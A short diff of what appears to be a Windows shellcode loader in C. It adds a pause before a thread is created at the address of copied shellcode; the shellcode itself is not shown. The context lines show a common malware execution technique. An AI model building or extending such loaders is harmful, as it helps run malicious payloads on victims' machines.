@@ -43,6 +43,8 @@ int main() {
     memcpy(exec, shellcode, shellcode_len);
     printf("[+] Shellcode copied, executing...\n");
 
+    system("pause");
+
     // Block 7: Create thread at shellcode address and wait
     HANDLE thread = CreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)exec, NULL, 0, NULL );
 
